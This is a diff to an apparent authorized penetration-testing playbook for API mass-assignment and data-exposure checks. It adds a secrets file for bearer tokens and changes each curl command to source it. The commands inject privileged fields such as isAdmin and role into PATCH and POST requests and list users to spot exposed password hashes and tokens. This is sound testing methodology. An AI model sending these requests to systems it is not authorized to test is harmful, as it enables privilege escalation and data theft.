@@ -23,7 +23,13 @@ function-level check (which operation you may call) is `vuln-bfla`.
   established by hand
 - Two accounts of different privilege where the engagement provides them; always at least one
   disposable object you own
+- Session variables: create `/workspace/.secrets.env` once. Every command below sources it, so
+  tokens stay out of the command lines and out of the evidence.
 - `engagement-conventions` read — marker is `pwned-<engagement_id>`
+
+```bash
+docker exec kratos-tools bash -lc 'umask 077; printf "TOKEN=%s\nLOW_TOKEN=%s\n" "PASTE_USER_TOKEN" "PASTE_LOW_PRIV_TOKEN" > /workspace/.secrets.env'
+```
 
 ## Phases
 
@@ -33,12 +39,12 @@ Read before writing. A response shows the field names the server itself uses, in
 UI never displays.
 
 ```bash
-docker exec kratos-tools bash -lc 'curl -s -H "Authorization: Bearer $TOKEN" "https://TARGET/api/v1/users/me" | jq -S . | tee /workspace/logs/vuln-mass-assignment/me.json'
+docker exec kratos-tools bash -lc '. /workspace/.secrets.env 2>/dev/null; curl -s -H "Authorization: Bearer $TOKEN" "https://TARGET/api/v1/users/me" | jq -S . | tee /workspace/logs/vuln-mass-assignment/me.json'
 ```
 
 ```bash
 # field inventory across two roles: differences are the interesting part
-docker exec kratos-tools bash -lc 'curl -s -H "Authorization: Bearer $TOKEN" "https://TARGET/api/v1/users/me" | jq -r "keys[]" | sort | tee /workspace/logs/vuln-mass-assignment/fields-self.txt'
+docker exec kratos-tools bash -lc '. /workspace/.secrets.env 2>/dev/null; curl -s -H "Authorization: Bearer $TOKEN" "https://TARGET/api/v1/users/me" | jq -r "keys[]" | sort | tee /workspace/logs/vuln-mass-assignment/fields-self.txt'
 ```
 
 Note every field that looks server-assigned: `id`, `role`, `isAdmin`, `is_staff`, `permissions`,
@@ -51,7 +57,7 @@ One legitimate update, exactly as the client sends it, so any later change is at
 injected field and not to the request shape.
 
 ```bash
-docker exec kratos-tools bash -lc 'curl -s -X PATCH -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" -d "{\"displayName\":\"pwned-ENGID\"}" "https://TARGET/api/v1/users/me" | jq -S . | tee /workspace/logs/vuln-mass-assignment/baseline.json'
+docker exec kratos-tools bash -lc '. /workspace/.secrets.env 2>/dev/null; curl -s -X PATCH -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" -d "{\"displayName\":\"pwned-ENGID\"}" "https://TARGET/api/v1/users/me" | jq -S . | tee /workspace/logs/vuln-mass-assignment/baseline.json'
 ```
 
 Confirm the marker appears on read-back. If the baseline does not persist, stop — the endpoint is
@@ -63,13 +69,13 @@ Single field per request. Bundling them makes the result unreadable and, if some
 cannot say which field did it.
 
 ```bash
-docker exec kratos-tools bash -lc 'for f in role isAdmin is_staff verified email_verified status plan credits; do code=$(curl -s -o /dev/null -w "%{http_code}" -X PATCH -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" -d "{\"$f\":\"pwned-ENGID\"}" "https://TARGET/api/v1/users/me"); echo "$f $code"; done | tee /workspace/logs/vuln-mass-assignment/inject.txt'
+docker exec kratos-tools bash -lc '. /workspace/.secrets.env 2>/dev/null; for f in role isAdmin is_staff verified email_verified status plan credits; do code=$(curl -s -o /dev/null -w "%{http_code}" -X PATCH -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" -d "{\"$f\":\"pwned-ENGID\"}" "https://TARGET/api/v1/users/me"); echo "$f $code"; done | tee /workspace/logs/vuln-mass-assignment/inject.txt'
 ```
 
 A `200` means the field was accepted syntactically — not that it bound. Always read back.
 
 ```bash
-docker exec kratos-tools bash -lc 'curl -s -H "Authorization: Bearer $TOKEN" "https://TARGET/api/v1/users/me" | jq -S . | tee /workspace/logs/vuln-mass-assignment/readback.json'
+docker exec kratos-tools bash -lc '. /workspace/.secrets.env 2>/dev/null; curl -s -H "Authorization: Bearer $TOKEN" "https://TARGET/api/v1/users/me" | jq -S . | tee /workspace/logs/vuln-mass-assignment/readback.json'
 ```
 
 Compare `readback.json` against `baseline.json`. A field that now carries `pwned-ENGID`, or a boolean
@@ -81,7 +87,7 @@ that flipped, is a binding defect.
 correct type, and use a value that is observable without granting you anything real.
 
 ```bash
-docker exec kratos-tools bash -lc 'for body in "{\"isAdmin\":true}" "{\"verified\":true}" "{\"role\":\"user\"}" "{\"plan\":\"free\"}"; do code=$(curl -s -o /dev/null -w "%{http_code}" -X PATCH -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" -d "$body" "https://TARGET/api/v1/users/me"); echo "$code $body"; done | tee /workspace/logs/vuln-mass-assignment/enums.txt'
+docker exec kratos-tools bash -lc '. /workspace/.secrets.env 2>/dev/null; for body in "{\"isAdmin\":true}" "{\"verified\":true}" "{\"role\":\"user\"}" "{\"plan\":\"free\"}"; do code=$(curl -s -o /dev/null -w "%{http_code}" -X PATCH -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" -d "$body" "https://TARGET/api/v1/users/me"); echo "$code $body"; done | tee /workspace/logs/vuln-mass-assignment/enums.txt'
 ```
 
 Set a value you already legitimately hold wherever possible. If you must try a higher privilege
@@ -94,7 +100,7 @@ accident is a privilege you now own.
 against the create operation, then delete the object and record the deletion.
 
 ```bash
-docker exec kratos-tools bash -lc 'curl -s -X POST -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" -d "{\"name\":\"pwned-ENGID\",\"role\":\"pwned-ENGID\"}" "https://TARGET/api/v1/projects" | jq -S . | tee /workspace/logs/vuln-mass-assignment/create.json'
+docker exec kratos-tools bash -lc '. /workspace/.secrets.env 2>/dev/null; curl -s -X POST -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" -d "{\"name\":\"pwned-ENGID\",\"role\":\"pwned-ENGID\"}" "https://TARGET/api/v1/projects" | jq -S . | tee /workspace/logs/vuln-mass-assignment/create.json'
 ```
 
 ### Phase 6 — Excessive data exposure
@@ -102,7 +108,7 @@ docker exec kratos-tools bash -lc 'curl -s -X POST -H "Authorization: Bearer $TO
 A binding defect is about what the server accepts. This is about what it returns.
 
 ```bash
-docker exec kratos-tools bash -lc 'curl -s -H "Authorization: Bearer $TOKEN" "https://TARGET/api/v1/users?limit=5" | jq -S ".[0] // ." | tee /workspace/logs/vuln-mass-assignment/list-sample.json'
+docker exec kratos-tools bash -lc '. /workspace/.secrets.env 2>/dev/null; curl -s -H "Authorization: Bearer $TOKEN" "https://TARGET/api/v1/users?limit=5" | jq -S ".[0] // ." | tee /workspace/logs/vuln-mass-assignment/list-sample.json'
 ```
 
 Report when a response carries `password`, `passwordHash`, `token`, `apiKey`, `secret`,
